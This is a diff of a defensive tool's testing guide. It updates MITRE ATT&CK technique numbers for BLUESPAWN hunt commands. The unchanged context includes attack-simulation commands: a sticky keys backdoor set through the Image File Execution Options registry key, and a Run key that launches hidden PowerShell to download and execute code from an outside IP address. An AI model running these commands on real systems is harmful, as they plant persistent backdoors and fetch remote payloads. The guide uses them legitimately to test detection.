@@ -9,16 +9,16 @@ You can launch monitor mode in one window and leave it open while performing any
 .\BLUESPAWN-client-x64.exe --monitor -a Normal --react=log --log=console,xml
 ```
 
-## T1015 - Accessibility Features
+## T1546 - Accessibility Features
 
 Install a sticky keys backdoor
 ```cmd
 reg add "HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Image File Execution Options\sethc.exe" /v Debugger /t REG_SZ /d "c:\windows\system32\cmd.exe"
 ```
 
-Perform a Hunt with BLUESPAWN for T1015
+Perform a Hunt with BLUESPAWN for T1546
 ```cmd
-.\BLUESPAWN-client-x64.exe --hunt -a Normal --hunts=T1015 --react=log,remove-value --log=console,xml
+.\BLUESPAWN-client-x64.exe --hunt -a Normal --hunts=T1546 --react=log,remove-value --log=console,xml
 ```
 
 ## T1055 - Process Injection
@@ -45,14 +45,14 @@ Perform a Hunt with BLUESPAWN for T1055
 ```
 
 
-## T1060 - Registry Run Keys / Startup Folder
+## T1547 - Registry Run Keys / Startup Folder
 
 Configure a malicious run key
 ```cmd
 reg add HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\Run /v Payload /d "powershell.exe -nop -w hidden -c \"IEX ((new-object net.webclient).downloadstring('http://172.20.243.5:80/a'))\"" /f
 ```
 
-Perform a Hunt with BLUESPAWN for T1060
+Perform a Hunt with BLUESPAWN for T1547 
 ```cmd
-.\BLUESPAWN-client-x64.exe --hunt -a Normal --hunts=T1060 --react=log,remove-value --log=console,xml
+.\BLUESPAWN-client-x64.exe --hunt -a Normal --hunts=T1547 --react=log,remove-value --log=console,xml
 ```
